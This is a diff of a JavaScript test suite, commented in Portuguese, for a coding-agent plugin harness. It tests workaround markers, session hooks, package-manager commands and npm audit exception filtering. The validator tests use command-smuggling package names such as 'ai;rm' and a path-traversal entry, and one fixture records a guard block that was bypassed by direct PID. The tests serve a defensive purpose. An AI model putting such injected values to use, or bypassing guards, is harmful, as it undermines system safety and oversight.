+  assert.match(md, /- \*\*guard nega wt stop legítimo\*\*\n  - Origem: `plugins\/flow\/scripts\/lib\/guard\.mjs`\n  - Contorno: PID direto\n  - Versões: flow /);
+  // link: liga à issue do harness e troca o marcador provisório (só dentro do projeto).
+  writeFileSync(join(d, "biome.json"), `// harness-workaround: pending:${rec.id}\n`);
+  writeFileSync(outside, `harness-workaround: pending:${rec.id}\n`);
+  const reg = join(d, ".harness/.findings.jsonl");
+  writeFileSync(reg, readFileSync(reg, "utf8").replace('"pasta"]', `"pasta","../${join("..", outside)}"]`));
+  assert.equal(f("link", rec.id, "org/harness").status, 2);
+  assert.equal(f("link", "zzz", "org/harness#7").status, 1);
+  const l = f("link", rec.id, "org/harness#7");
+  assert.equal(l.status, 0, l.stderr);
+  assert.match(l.stdout, /marcador preenchido em biome\.json$/m);
+  assert.match(l.stderr, /aviso: marcador não preenchido em link\.txt, pasta, \.\.\//);
+  assert.equal(readFileSync(join(d, "biome.json"), "utf8"), "// harness-workaround: org/harness#7\n");
+  assert.equal(readFileSync(outside, "utf8"), `harness-workaround: pending:${rec.id}\n`, "nada escrito fora do projeto");
+  assert.equal(f("link", rec.id, "org/harness#7").status, 0, "link repetido não falha");
+  assert.match(f("list").stdout, /\(org\/harness#7\)/);
+  // Linha corrompida não derruba; clear por id e depois todos.
+  writeFileSync(reg, readFileSync(reg, "utf8") + "{quebrado\n");
+  assert.equal(JSON.parse(f("list", "--json").stdout).length, 2);
+  assert.match(f("clear", rec.id).stdout, /^1 achado/);
+  assert.match(readFileSync(reg, "utf8"), /\{quebrado\n$/, "linha ilegível preservada");
+  assert.match(f("clear").stdout, /^1 achado/);
+  assert.equal(f("list").stdout.trim(), "nenhum achado pendente");
+});
+
+test("findings: versões pelo layout do cache do Claude Code (mais recente, semver) e do repo (#145)", () => {
+  const c = mkdtempSync(join(tmpdir(), "plugins-cache-"));
+  const put = (dir, m) => {
+    mkdirSync(join(c, dir, ".claude-plugin"), { recursive: true });
+    writeFileSync(join(c, dir, ".claude-plugin/plugin.json"), typeof m === "string" ? m : JSON.stringify(m));
+  };
+  put("mk/flow/1.10.0", { name: "flow", version: "1.10.0" });
+  put("mk/flow/1.9.0", { name: "flow", version: "1.9.0" });
+  put("mk/sdd/0.9.0", { name: "sdd", version: "0.9.0" });
+  put("mk/sdd/0.10.0-rc.1", { name: "sdd", version: "0.10.0-rc.1" });
+  put("mk/sdd/0.10.0", { name: "sdd", version: "0.10.0" });
+  put("mk/qa/1.0.0", "{inválido");
+  assert.deepEqual(pluginVersions(join(c, "mk/flow/1.10.0")), { flow: "1.10.0", sdd: "0.10.0" });
+  assert.ok(cmpSemver("0.10.0-rc.1", "0.10.0") < 0 && cmpSemver("1.10.0", "1.9.0") > 0);
+  put("repo/plugins/flow", { name: "flow", version: "2.0.0" });
+  put("repo/plugins/qa", { name: "qa", version: "0.1.0" });
+  mkdirSync(join(c, "repo/plugins/sem-manifesto"));
+  assert.deepEqual(pluginVersions(join(c, "repo/plugins/flow")), { flow: "2.0.0", qa: "0.1.0" });
+});
+
+test("hook session: avisa plugin atualizado e contorno de issue fechada, uma vez (#146)", () => {
+  const g = fakeGh();
+  const cache = mkdtempSync(join(tmpdir(), "session-cache-"));
+  const hook = join(import.meta.dirname, "../plugins/flow/scripts/hooks.mjs");
+  const session = (env = {}) => {
+    const t = Date.now();
+    const r = spawnSync(process.execPath, [hook, "session"], { cwd: g.dir, input: JSON.stringify({ cwd: g.dir, session_id: "t146" }), encoding: "utf8", env: { ...process.env, PATH: `${g.bin}:${process.env.PATH}`, XDG_CACHE_HOME: cache, CLAUDE_ENV_FILE: "", ...env } });
+    assert.equal(r.status, 0, r.stderr);
+    return { out: r.stdout, ms: Date.now() - t };
+  };
+  const notices = (out) => out.split("\n").filter((l) => /atualizados|foi fechada/.test(l));
+  // Primeira sessão, sem marcador: nada a avisar e nenhuma chamada ao GitHub.
+  assert.deepEqual(notices(session().out), []);
+  assert.deepEqual(g.calls(), []);
+  // Contorno marcado, issue aberta: consulta, não avisa; no mesmo dia, nem consulta de novo.
+  writeFileSync(join(g.dir, "biome.json"), "// harness-workaround: org/harness#7\n");
+  writeFileSync(join(g.dir, "ignorado.txt"), "harness-workaround: org/harness#8\n");
+  writeFileSync(join(g.dir, ".gitignore"), "ignorado.txt\n");
+  const H = "repos/org/harness";
+  g.route(`GET ${H}/issues/7`, { number: 7, title: "x", state: "open", html_url: "u", labels: [] });
+  g.route(`GET ${H}/issues/7/comments?per_page=100&page=1`, []);
+  assert.deepEqual(notices(session().out), []);
+  assert.ok(g.calls().some((c) => c.includes(`${H}/issues/7`)));
+  assert.ok(!g.calls().some((c) => c.includes("issues/8")), "arquivo ignorado pelo git não conta");
+  g.clearCalls();
+  session();
+  assert.deepEqual(g.calls(), []);
+  // Plugin atualizado (versão vista antes era outra): avisa a troca, reconsulta e acha a issue fechada.
+  const [f] = readdirSync(join(cache, "agent-harness"));
+  const st = JSON.parse(readFileSync(join(cache, "agent-harness", f), "utf8"));
+  st.versions.flow = "0.0.1";
+  writeFileSync(join(cache, "agent-harness", f), JSON.stringify(st));
+  g.route(`GET ${H}/issues/7`, { number: 7, title: "x", state: "closed", html_url: "u", labels: [] });
+  const n = notices(session().out);
+  assert.equal(n.length, 2, n.join("\n"));
+  assert.match(n[0], /plugins atualizados desde a última sessão: flow 0\.0\.1 → \d/);
+  assert.match(n[1], /org\/harness#7 foi fechada no harness; 1 contorno\(s\) talvez removível\(is\) em biome\.json:1/);
+  // Já avisado: a próxima sessão fica calada e não consulta (fechada fica no cache).
+  g.clearCalls();
+  assert.deepEqual(notices(session().out), []);
+  assert.deepEqual(g.calls(), []);
+});
+
+test("harness-update: marcadores, versões e estado corrompido (#146)", () => {
+  const d = mkdtempSync(join(tmpdir(), "markers-"));
+  execFileSync("git", ["init", "-q"], { cwd: d });
+  mkdirSync(join(d, "node_modules/x"), { recursive: true });
+  writeFileSync(join(d, "node_modules/x/a.js"), "// harness-workaround: o/h#1\n");
+  writeFileSync(join(d, "a.js"), "x // harness-workaround: o/h#2 e harness-workaround: o/h#3\n// harness-workaround: --flag/h#4\n");
+  writeFileSync(join(d, "bin.dat"), Buffer.from([0, 1, 2, ...Buffer.from("harness-workaround: o/h#5")]));
+  assert.deepEqual(findMarkers(d).map((m) => `${m.file}:${m.line}:${m.ref}`), ["a.js:1:o/h#2", "a.js:1:o/h#3"]);
+  assert.deepEqual(findMarkers(d, { timeout: 0 }), []);
+  assert.deepEqual(versionChanges(undefined, { flow: "1.0.0" }), []);
+  assert.deepEqual(versionChanges({ flow: "1.0.0", velho: "0.1.0" }, { flow: "1.1.0", novo: "0.1.0" }), [{ name: "flow", from: "1.0.0", to: "1.1.0" }]);
+  const f = join(d, "state.json");
+  writeFileSync(f, "lixo");
+  assert.equal(readState(f), null);
+  writeFileSync(f, JSON.stringify({ versions: { flow: "1.0.0", x: 3 }, issues: { "o/h#1": { state: "closed", at: 5 }, "o/h#2": { state: "open" }, "o/h#3": "x" } }));
+  assert.deepEqual(readState(f), { versions: { flow: "1.0.0" }, issues: { "o/h#1": { state: "closed", at: 5 } } });
+  writeFileSync(f, JSON.stringify({ versions: [], issues: "x" }));
+  assert.deepEqual(readState(f), { versions: undefined, issues: {} });
+});
+
+test("harness-update: consulta que falha conta como checagem e encerra a sessão (#146)", () => {
+  const d = mkdtempSync(join(tmpdir(), "notice-"));
+  execFileSync("git", ["init", "-q"], { cwd: d });
+  writeFileSync(join(d, "a.js"), "// harness-workaround: o/h#1\n// harness-workaround: o/h#2\n");
+  const prevCache = process.env.XDG_CACHE_HOME;
+  process.env.XDG_CACHE_HOME = mkdtempSync(join(tmpdir(), "notice-cache-"));
+  try {
+    const asked = [];
+    const ask = (answer) => (ref) => (asked.push(ref), answer);
+    const run = (answer, versions = { flow: "1.0.0" }, now = Date.now()) => sessionNotice({ root: d, mainRoot: d, versions, issueState: ask(answer), now });
+    assert.deepEqual(run(null), []);
+    assert.deepEqual(asked, ["o/h#1"], "para na primeira falha");
+    asked.length = 0;
+    run(null);
+    assert.deepEqual(asked, ["o/h#2"], "o que falhou não toma a fila");
+    asked.length = 0;
+    run(null);
+    assert.deepEqual(asked, [], "falhas recentes contam como checagem");
+    // Update com a rede de volta: reconsulta, avisa a troca e a issue fechada.
+    const lines = run("closed", { flow: "1.1.0" });
+    assert.match(lines[0], /flow 1\.0\.0 → 1\.1\.0/);
+    assert.equal(lines.filter((l) => /foi fechada/.test(l)).length, 2);
+  } finally {
+    if (prevCache === undefined) delete process.env.XDG_CACHE_HOME;
+    else process.env.XDG_CACHE_HOME = prevCache;
+  }
+});
+
+test("hook session: sem rede, segue calado e dentro do prazo (#146)", () => {
+  const g = fakeGh();
+  const cache = mkdtempSync(join(tmpdir(), "session-cache-"));
+  writeFileSync(join(g.dir, "a.txt"), "harness-workaround: org/harness#1\nharness-workaround: org/harness#2\nharness-workaround: org/harness#3\nharness-workaround: org/harness#4\nharness-workaround: org/harness#5\nharness-workaround: org/harness#6\n");
+  // gh que trava (rede presa): cada consulta é cortada e o conjunto respeita o prazo.
+  writeFileSync(join(g.bin, "gh"), "#!/bin/sh\nexec sleep 30\n", { mode: 0o755 });
+  const t = Date.now();
+  const r = spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/hooks.mjs"), "session"], { cwd: g.dir, input: JSON.stringify({ cwd: g.dir }), encoding: "utf8", env: { ...process.env, PATH: `${g.bin}:${process.env.PATH}`, XDG_CACHE_HOME: cache, CLAUDE_ENV_FILE: "" } });
+  const ms = Date.now() - t;
+  assert.equal(r.status, 0, r.stderr);
+  assert.match(r.stdout, /^agent-harness: forge=github/);
+  assert.doesNotMatch(r.stdout, /foi fechada|atualizados/);
+  assert.ok(ms < 13000, `hook levou ${ms} ms (timeout do hook: 15 s)`);
+  // gh ausente: também calado.
+  writeFileSync(join(g.bin, "gh"), "#!/bin/sh\nexit 127\n", { mode: 0o755 });
+  const r2 = spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/hooks.mjs"), "session"], { cwd: g.dir, input: "{}", encoding: "utf8", env: { ...process.env, PATH: `${g.bin}:${process.env.PATH}`, XDG_CACHE_HOME: cache, CLAUDE_ENV_FILE: "" } });
+  assert.equal(r2.status, 0);
+  assert.doesNotMatch(r2.stdout, /foi fechada/);
+});
+
+test("forge info pela REST: nome canônico e branch padrão", () => {
+  const g = fakeGh();
+  g.route(`GET ${R}`, { full_name: "acme-corp/app", default_branch: "develop", html_url: "https://github.com/acme-corp/app" });
+  g.route("GET user", { login: "ana" });
+  const r = g.forge("info");
+  assert.equal(r.status, 0, r.stderr);
+  const info = JSON.parse(r.stdout);
+  assert.deepEqual([info.repo, info.defaultBranch, info.user], ["acme-corp/app", "develop", "ana"]);
+  // delete_branch_on_merge só vem para admin: ausente vira null.
+  assert.equal(info.deleteBranchOnMerge, null);
+  g.route(`GET ${R}`, { full_name: "acme-corp/app", default_branch: "develop", html_url: "u", delete_branch_on_merge: true });
+  assert.equal(JSON.parse(g.forge("info").stdout).deleteBranchOnMerge, true);
+  onlyRest(g.calls());
 });
 
 test("pm: detecta pelo lockfile", () => {
@@ -336,6 +956,104 @@ test("pm: audit do yarn 1 só falha com alta ou crítica (máscara 8|16 da saíd
   for (const bad of [8, 16, 12, 31]) assert.notEqual(status(bad), 0, `saída ${bad} devia falhar`);
 });
 
+test("pm view: metadados do registro por gerenciador; yarn 1 com vários campos cai no npm view (#298)", () => {
+  const f = ["version", "time"];
+  assert.deepEqual(viewCmd({ name: "npm" }, "ai", f, { json: true }), ["npm", "view", "ai", "version", "time", "--json"]);
+  assert.deepEqual(viewCmd({ name: "pnpm" }, "ai", f), ["pnpm", "view", "ai", "version", "time"]);
+  assert.deepEqual(viewCmd({ name: "yarn", version: "4.5.0" }, "ai", f, { json: true }), ["yarn", "npm", "info", "ai", "--fields", "version,time", "--json"]);
+  assert.deepEqual(viewCmd({ name: "yarn", version: "4.5.0" }, "ai"), ["yarn", "npm", "info", "ai"]);
+  assert.deepEqual(viewCmd({ name: "yarn", version: "1.22.22" }, "ai", ["version"]), ["yarn", "info", "ai", "version"]);
+  assert.equal(viewFallback({ name: "yarn", version: "1.22.22" }, ["version"]), null);
+  assert.match(viewFallback({ name: "yarn", version: "1.22.22" }, f), /yarn 1/);
+  assert.deepEqual(viewCmd({ name: "yarn", version: "1.22.22" }, "ai", f), ["npm", "view", "ai", "version", "time"]);
+  assert.deepEqual(viewCmd({ name: "bun" }, "ai", ["version"], { json: true }), ["bun", "pm", "view", "ai", "version", "--json"]);
+  const d = dir({ "package.json": pkg(), "package-lock.json": "{}" });
+  execFileSync("git", ["init", "-q"], { cwd: d });
+  const pmCli = (...args) => spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/pm.mjs"), ...args], { cwd: d, encoding: "utf8" });
+  assert.equal(pmCli("cmd", "view", "@nestjs/ai", "version", "time", "--json").stdout.trim(), "npm view @nestjs/ai version time --json");
+  // --json em qualquer posição não engole o campo seguinte.
+  assert.equal(pmCli("cmd", "view", "ai", "--json", "version", "time").stdout.trim(), "npm view ai version time --json");
+  assert.equal(pmCli("cmd", "view", "ai@^7", "dist-tags.latest", "versions[0]").stdout.trim(), "npm view ai@^7 dist-tags.latest versions[0]");
+  const none = pmCli("cmd", "view");
+  assert.equal(none.status, 2);
+  assert.match(none.stderr, /falta o pacote/);
+  for (const [args, msg] of [
+    [["ai", "--fields", "version"], /opção desconhecida --fields/],
+    [["ai", "-x"], /opção desconhecida -x/],
+    [["-ai"], /opção desconhecida -ai/],
+    [["ai;rm"], /nome de pacote inválido/],
+    [["ai", "a;b"], /campo inválido: a;b/],
+  ]) {
+    const r = pmCli("cmd", "view", ...args);
+    assert.equal(r.status, 2, args.join(" "));
+    assert.match(r.stderr, msg);
+  }
+});
+
+test("pm add: dependência pelo gerenciador do projeto; -w do pnpm e -W do Yarn 1 na raiz do workspace (#342)", () => {
+  assert.deepEqual(addCmd({ name: "npm" }, ["jscpd"], { dev: true, exact: true }), ["npm", "install", "--save-dev", "--save-exact", "jscpd"]);
+  assert.deepEqual(addCmd({ name: "npm" }, ["zod"], { workspaceRoot: true }), ["npm", "install", "zod"]);
+  assert.deepEqual(addCmd({ name: "pnpm" }, ["jscpd"], { dev: true, workspaceRoot: true }), ["pnpm", "add", "-D", "-w", "jscpd"]);
+  assert.deepEqual(addCmd({ name: "pnpm" }, ["a", "b"], { exact: true }), ["pnpm", "add", "--save-exact", "a", "b"]);
+  assert.deepEqual(addCmd({ name: "yarn", version: "1.22.22" }, ["x"], { dev: true, exact: true, workspaceRoot: true }), ["yarn", "add", "-D", "-E", "-W", "x"]);
+  assert.deepEqual(addCmd({ name: "yarn", version: "4.5.0" }, ["x"], { workspaceRoot: true }), ["yarn", "add", "x"]);
+  assert.deepEqual(addCmd({ name: "bun" }, ["x"], { dev: true, exact: true }), ["bun", "add", "-d", "--exact", "x"]);
+  assert.throws(() => addCmd({ name: "npm" }, []), /falta o pacote/);
+  assert.deepEqual(addCmd({ name: "yarn", version: null }, ["x"], { workspaceRoot: true, yarnClassic: false }), ["yarn", "add", "x"]);
+
+  // Raiz de workspace por `workspaces` (lista ou { packages }); lista vazia não conta.
+  const ws = (workspaces, extra = {}) => dir({ "package.json": pkg({ workspaces }), ...extra });
+  assert.equal(isWorkspaceRoot(ws(["apps/*"])), true);
+  assert.equal(isWorkspaceRoot(ws({ packages: ["apps/*"] })), true);
+  assert.equal(isWorkspaceRoot(ws([])), false);
+  assert.equal(isWorkspaceRoot(dir({ "package.json": pkg() })), false);
+  // Yarn sem versão (yarn.lock sem packageManager): .yarnrc.yml indica o berry, que não tem -W.
+  assert.equal(yarnClassicAt({ name: "yarn", version: null }, ws(["a"], { ".yarnrc.yml": "nodeLinker: node-modules" })), false);
+  assert.equal(yarnClassicAt({ name: "yarn", version: null }, ws(["a"])), true);
+  assert.equal(yarnClassicAt({ name: "yarn", version: "4.5.0" }, ws(["a"])), false);
+  const y1 = ws(["apps/*"], { "yarn.lock": "" });
+  execFileSync("git", ["init", "-q"], { cwd: y1 });
+  const y1Out = spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/pm.mjs"), "cmd", "add", "-D", "x"], { cwd: y1, encoding: "utf8" });
+  // Sem yarn no PATH, o resolveCmd prefixa o corepack.
+  assert.equal(y1Out.stdout.trim().replace(/^corepack /, ""), "yarn add -D -W x");
+
+  const d = dir({ "package.json": pkg({ private: true, packageManager: "pnpm@10.0.0" }), "pnpm-workspace.yaml": 'packages: ["apps/*"]' });
+  mkdirSync(join(d, "apps/web"), { recursive: true });
+  writeFileSync(join(d, "apps/web/package.json"), JSON.stringify({ name: "web" }));
+  execFileSync("git", ["init", "-q"], { cwd: d });
+  const pmCli = (cwd, ...args) => spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/pm.mjs"), ...args], { cwd, encoding: "utf8" });
+  const printed = (cwd, ...args) => pmCli(cwd, ...args).stdout.trim().replace(/^corepack /, "");
+  assert.equal(printed(d, "cmd", "add", "-D", "jscpd"), "pnpm add -D -w jscpd");
+  // --dev antes do pacote não engole o nome (argumentos crus, não o parseArgs).
+  assert.equal(printed(d, "cmd", "add", "--dev", "--exact", "jscpd@4.0.5", "zod"), "pnpm add -D --save-exact -w jscpd@4.0.5 zod");
+  const web = join(d, "apps/web");
+  assert.equal(printed(web, "cmd", "add", "zod"), "pnpm add zod", "no pacote do workspace, sem -w");
+  assert.equal(printed(web, "--root", "cmd", "add", "-D", "x"), "pnpm add -D -w x");
+  for (const [args, msg] of [[["add"], /falta o pacote/], [["add", "-D"], /falta o pacote/], [["add", "--global", "x"], /opção desconhecida --global/], [["add", "x;rm"], /nome de pacote inválido/], [["--filter", "web", "add", "x"], /--filter vale só/]]) {
+    const r = pmCli(d, ...args);
+    assert.equal(r.status, 2, args.join(" "));
+    assert.match(r.stderr, msg);
+  }
+});
+
+test("pm dlx: ferramenta sem instalar, por gerenciador; Yarn 1 cai no npx --yes", () => {
+  assert.deepEqual(dlxCmd({ name: "npm" }, "jscpd", ["."]), ["npx", "--yes", "jscpd", "."]);
+  assert.deepEqual(dlxCmd({ name: "pnpm" }, "jscpd", ["."]), ["pnpm", "dlx", "jscpd", "."]);
+  assert.deepEqual(dlxCmd({ name: "yarn", version: "4.5.0" }, "jscpd", []), ["yarn", "dlx", "jscpd"]);
+  assert.deepEqual(dlxCmd({ name: "yarn", version: "1.22.22" }, "jscpd", []), ["npx", "--yes", "jscpd"]);
+  assert.deepEqual(dlxCmd({ name: "bun" }, "jscpd", ["--min-tokens", "60"]), ["bunx", "jscpd", "--min-tokens", "60"]);
+  const d = dir({ "package.json": pkg(), "package-lock.json": "{}" });
+  execFileSync("git", ["init", "-q"], { cwd: d });
+  const pmCli = (...args) => spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/pm.mjs"), ...args], { cwd: d, encoding: "utf8" });
+  assert.equal(pmCli("cmd", "dlx", "jscpd", ".", "--min-tokens", "60").stdout.trim(), "npx --yes jscpd . --min-tokens 60");
+  assert.equal(pmCli("cmd", "dlx", "jscpd", "--", "--min-tokens", "60").stdout.trim(), "npx --yes jscpd --min-tokens 60");
+  assert.equal(pmCli("--root", "cmd", "dlx", "jscpd").stdout.trim(), "npx --yes jscpd");
+  const noPkg = pmCli("dlx");
+  assert.equal(noPkg.status, 2);
+  assert.match(noPkg.stderr, /pacote/);
+  assert.equal(pmCli("--filter", "web", "dlx", "x").status, 2);
+});
+
 test("pm cmd audit: produção por padrão, --all inclui dev", () => {
   // npm: sempre presente junto do Node (pnpm fora do PATH vira `corepack pnpm`).
   const d = dir({ "package.json": pkg(), "package-lock.json": "{}" });
@@ -348,6 +1066,163 @@ test("pm cmd audit: produção por padrão, --all inclui dev", () => {
   execFileSync("git", ["init", "-q"], { cwd: y });
   const out = execFileSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/pm.mjs"), "cmd", "audit"], { cwd: y, encoding: "utf8" }).trim();
   assert.match(out, /^(corepack )?yarn audit --level high --groups dependencies \|\| \[ \$\(\( \$\? & 24 \)\) -eq 0 \]$/);
+});
+
+// Relatórios JSON reais (recortados) de cada gerenciador: lodash 4.17.20 e minimist 1.2.0 em produção.
+const LODASH = "https://github.com/advisories/GHSA-35jh-r3h4-6jhm";
+const MINIMIST = "https://github.com/advisories/GHSA-xvch-5gv4-984h";
+const AUDIT_JSON = {
+  npm: JSON.stringify({ auditReportVersion: 2, vulnerabilities: {
+    lodash: { name: "lodash", severity: "high", via: [{ source: 1106913, name: "lodash", title: "Command Injection in lodash", url: LODASH, severity: "high" }, { source: 1108258, name: "lodash", title: "ReDoS", url: "https://github.com/advisories/GHSA-29mw-wpgm-hmr9", severity: "moderate" }] },
+    pai: { name: "pai", severity: "critical", via: ["minimist"] },
+    minimist: { name: "minimist", severity: "critical", via: [{ source: 1097678, name: "minimist", title: "Prototype Pollution in minimist", url: MINIMIST, severity: "critical" }] },
+  }, metadata: { vulnerabilities: { high: 1, critical: 2 } } }),
+  pnpm: JSON.stringify({ advisories: {
+    1106913: { id: 1106913, title: "Command Injection in lodash", module_name: "lodash", severity: "high", github_advisory_id: "GHSA-35jh-r3h4-6jhm", url: LODASH },
+    1097678: { id: 1097678, title: "Prototype Pollution in minimist", module_name: "minimist", severity: "critical", github_advisory_id: "GHSA-xvch-5gv4-984h", url: MINIMIST },
+  }, metadata: {} }),
+  // yarn 1: as references citam GHSA de outros advisories; vale o github_advisory_id.
+  yarn1: [
+    { type: "warning", data: "package.json: No license field" },
+    { type: "auditAdvisory", data: { advisory: { id: 1106913, title: "Command Injection in lodash", module_name: "lodash", severity: "high", github_advisory_id: "GHSA-35jh-r3h4-6jhm", references: "- https://github.com/advisories/GHSA-r5fr-rjxr-66jc", url: LODASH } } },
+    { type: "auditAdvisory", data: { advisory: { id: 1097678, title: "Prototype Pollution in minimist", module_name: "minimist", severity: "critical", github_advisory_id: "GHSA-xvch-5gv4-984h", url: MINIMIST } } },
+    { type: "auditSummary", data: { vulnerabilities: { high: 1, critical: 1 } } },
+  ].map((l) => JSON.stringify(l)).join("\n"),
+  yarn4: [
+    { value: "lodash", children: { ID: 1106913, Issue: "Command Injection in lodash", URL: LODASH, Severity: "high" } },
+    { value: "minimist", children: { ID: 1097678, Issue: "Prototype Pollution in minimist", URL: MINIMIST, Severity: "critical" } },
+  ].map((l) => JSON.stringify(l)).join("\n"),
+  bun: JSON.stringify({ lodash: [{ id: 1106913, url: LODASH, title: "Command Injection in lodash", severity: "high" }], minimist: [{ id: 1097678, url: MINIMIST, title: "Prototype Pollution in minimist", severity: "critical" }] }),
+};
+const ign = (id, until, extra = {}) => ({ id, reason: "sem alcance: só em script de build", issue: "#9", until, ...extra });
+
+test("audit: lê o JSON de npm, pnpm, yarn 1, yarn ≥ 2 e bun (GHSA, severidade e pacote)", () => {
+  for (const [pm, text] of Object.entries(AUDIT_JSON)) {
+    const grave = auditFindings(text).filter((f) => ["high", "critical"].includes(f.severity)).map((f) => `${f.id} ${f.severity} ${f.name}`).sort();
+    assert.deepEqual(grave, ["GHSA-35jh-r3h4-6jhm high lodash", "GHSA-xvch-5gv4-984h critical minimist"], pm);
+  }
+  assert.deepEqual(auditFindings(""), []);
+  assert.throws(() => auditFindings("npm ERR! network"), /JSON/);
+  assert.throws(() => auditFindings(JSON.stringify({ error: { code: "ENOAUDIT", summary: "registry fora" } })), /erro/);
+});
+
+test("audit: exceção vigente filtra pelo GHSA; sem exceções, qualquer alta ou crítica falha", () => {
+  const today = "2026-11-21";
+  for (const [pm, text] of Object.entries(AUDIT_JSON)) {
+    assert.equal(auditVerdict(text, 1, [], today).ok, false, pm);
+    const one = auditVerdict(text, 1, [ign("GHSA-35jh-r3h4-6jhm", "2026-12-31")], today);
+    assert.equal(one.ok, false, pm);
+    assert.match(one.lines.join("\n"), /✗ GHSA-xvch-5gv4-984h \(critical, minimist\)/);
+    assert.match(one.lines.join("\n"), /GHSA-35jh-r3h4-6jhm \(high, lodash\) ignorado até 2026-12-31 \(issue #9\)/);
+    // o id é comparado sem diferenciar caixa no corpo do GHSA
+    const both = auditVerdict(text, 1, [ign("GHSA-35JH-R3H4-6JHM", "2026-12-31"), ign("GHSA-xvch-5gv4-984h", today)], today);
+    assert.equal(both.ok, true, `${pm}: ${both.lines.join("\n")}`);
+  }
+  // Exceção que não aparece mais: aviso para remover, não falha.
+  const stale = auditVerdict(AUDIT_JSON.pnpm, 1, [ign("GHSA-35jh-r3h4-6jhm", "2026-12-31"), ign("GHSA-xvch-5gv4-984h", "2026-12-31"), ign("GHSA-aaaa-bbbb-cccc", "2026-12-31")], today);
+  assert.equal(stale.ok, true);
+  assert.match(stale.lines.join("\n"), /GHSA-aaaa-bbbb-cccc não aparece neste audit/);
+  // Saída limpa (yarn ≥ 2 não imprime nada) passa; exit ≠ 0 sem relatório falha (rede, registry).
+  assert.equal(auditVerdict("", 0, [ign("GHSA-35jh-r3h4-6jhm", "2026-12-31")], today).ok, true);
+  assert.equal(auditVerdict("", 1, [ign("GHSA-35jh-r3h4-6jhm", "2026-12-31")], today).ok, false);
+  assert.equal(auditVerdict("<html>", 0, [], today).ok, false);
+});
+
+test("audit: exceção vencida falha mesmo sem o advisory no relatório (data injetada)", () => {
+  const e = ign("GHSA-35jh-r3h4-6jhm", "2026-11-20");
+  const r = auditVerdict(AUDIT_JSON.pnpm, 1, [e, ign("GHSA-xvch-5gv4-984h", "2027-01-01")], "2026-11-21");
+  assert.equal(r.ok, false);
+  assert.match(r.lines.join("\n"), /exceção GHSA-35jh-r3h4-6jhm venceu em 2026-11-20 \(issue #9\): revise-a em deps\.auditIgnore/);
+  // O próprio dia de `until` ainda vale.
+  assert.equal(auditVerdict(AUDIT_JSON.pnpm, 1, [ign("GHSA-35jh-r3h4-6jhm", "2026-11-21"), ign("GHSA-xvch-5gv4-984h", "2026-11-21")], "2026-11-21").ok, true);
+  assert.equal(auditVerdict(JSON.stringify({ advisories: {} }), 0, [e], "2026-11-21").ok, false);
+  const st = auditIgnoreStatus([e, ign("GHSA-xvch-5gv4-984h", "2026-11-21")], "2026-11-21");
+  assert.deepEqual([st.active.map((x) => x.id), st.expired.map((x) => x.id), st.errors], [["GHSA-xvch-5gv4-984h"], ["GHSA-35jh-r3h4-6jhm"], []]);
+});
+
+test("audit: entrada sem GHSA, motivo, issue ou data válida é inválida", () => {
+  const today = "2026-11-21";
+  assert.deepEqual(auditIgnoreStatus(undefined, today), { active: [], expired: [], errors: [] });
+  assert.deepEqual(auditIgnoreStatus([], today), { active: [], expired: [], errors: [] });
+  assert.match(auditIgnoreStatus({}, today).errors[0], /lista/);
+  const errs = (e) => auditIgnoreStatus([e], today).errors.join("\n");
+  assert.match(errs(ign("CVE-2021-23337", "2026-12-31")), /id deve ser um GHSA/);
+  assert.match(errs(ign("GHSA-35jh-r3h4-6jhm", "2026-12-31", { issue: undefined })), /falta issue/);
+  assert.match(errs(ign("GHSA-35jh-r3h4-6jhm", "2026-12-31", { issue: "" })), /falta issue/);
+  assert.match(errs(ign("GHSA-35jh-r3h4-6jhm", "2026-12-31", { reason: " " })), /falta reason/);
+  assert.match(errs(ign("GHSA-35jh-r3h4-6jhm", "31/12/2026")), /until/);
+  assert.match(errs(ign("GHSA-35jh-r3h4-6jhm", "2026-02-30")), /until/);
+  assert.equal(errs(ign("GHSA-35jh-r3h4-6jhm", "2026-12-31", { issue: 12 })), "");
+  assert.match(auditIgnoreStatus([ign("GHSA-35jh-r3h4-6jhm", "2026-12-31"), ign("GHSA-35JH-r3h4-6jhm", "2026-12-31")], today).errors[0], /repetido/);
+});
+
+test("audit: o script do CI é o mesmo filtro, com as exceções embutidas e a data do runner", () => {
+  const d = mkdtempSync(join(tmpdir(), "audit-ci-"));
+  writeFileSync(join(d, "audit.json"), AUDIT_JSON.npm);
+  const script = auditScript([ign("GHSA-35jh-r3h4-6jhm", "2999-12-31"), ign("GHSA-xvch-5gv4-984h", "2999-12-31")]);
+  assert.doesNotMatch(script, /\$\{\{/, "nada que o Actions interprete como expressão");
+  const ok = spawnSync(process.execPath, ["-", join(d, "audit.json"), "1"], { input: script, encoding: "utf8" });
+  assert.equal(ok.status, 0, ok.stdout + ok.stderr);
+  const expired = auditScript([ign("GHSA-35jh-r3h4-6jhm", "2000-01-01"), ign("GHSA-xvch-5gv4-984h", "2999-12-31")]);
+  const bad = spawnSync(process.execPath, ["-", join(d, "audit.json"), "1"], { input: expired, encoding: "utf8" });
+  assert.equal(bad.status, 1);
+  assert.match(bad.stdout, /venceu em 2000-01-01/);
+});
+
+test("pm audit: com deps.auditIgnore lê o JSON e filtra; sem exceções, o comando de sempre", () => {
+  const d = dir({ "package.json": pkg(), "package-lock.json": "{}" });
+  execFileSync("git", ["init", "-q"], { cwd: d });
+  mkdirSync(join(d, ".harness"));
+  // npm falso: com --json imprime o relatório; sem ele, registra a chamada e sai 1 (o audit de sempre).
+  const bin = mkdtempSync(join(tmpdir(), "npm-audit-"));
+  writeFileSync(join(d, "report.json"), AUDIT_JSON.npm);
+  writeFileSync(join(bin, "npm"), `#!/bin/sh\necho "$*" > "${d}/args"\ncase "$*" in *--json*) cat "${d}/report.json"; exit 1;; esac\nexit 1\n`, { mode: 0o755 });
+  const cfg = (auditIgnore) => writeFileSync(join(d, ".harness/config.json"), JSON.stringify({ deps: { auditIgnore } }));
+  const pmAudit = (...args) => spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/pm.mjs"), "audit", ...args], { cwd: d, encoding: "utf8", env: { ...process.env, PATH: `${bin}:${process.env.PATH}` } });
+  cfg(undefined);
